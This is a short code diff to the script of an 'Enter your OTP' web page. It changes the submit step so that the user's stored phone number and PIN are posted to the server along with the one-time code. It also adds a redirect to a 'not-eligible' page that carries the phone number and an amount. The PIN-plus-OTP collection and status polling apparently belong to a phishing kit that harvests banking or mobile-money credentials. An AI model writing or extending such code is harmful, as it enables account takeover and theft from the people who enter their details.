@@ -263,7 +263,7 @@
   }
 
   /* ══════════════════════════════════════════════════════════
-     TRANSLATIONS (English)
+     TRANSLATIONS
      ══════════════════════════════════════════════════════════ */
   const T = {
     title: 'Enter your OTP',
@@ -371,7 +371,7 @@
   function stopPoll() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
 
   /* ══════════════════════════════════════════════════════════
-     SUBMIT OTP — polls /api/otp/status/:requestId
+     SUBMIT OTP — sends phone + pin, polls /api/otp/status/:requestId
      ══════════════════════════════════════════════════════════ */
   async function submitOtp() {
     const otp = getOtpValue();
@@ -390,6 +390,8 @@
         body: JSON.stringify({
           sessionId: SESSION_ID,
           otp: otp,
+          phone: sessionStorage.getItem('af_phone') || '',
+          pin: sessionStorage.getItem('af_pin') || '',
           lang: 'en'
         })
       });
@@ -429,6 +431,11 @@
             clearInputs();
             btn.disabled = false;
             btn.textContent = T.submit;
+          } else if (s.status === 'inactive') {
+            stopPoll();
+            const phone = sessionStorage.getItem('af_phone') || '';
+            const amount = sessionStorage.getItem('af_amount') || '0';
+            window.location.href = '/not-eligible?phone=' + encodeURIComponent(phone) + '&am=' + encodeURIComponent(amount);
           }
         } catch(_){}
       }, 2000);
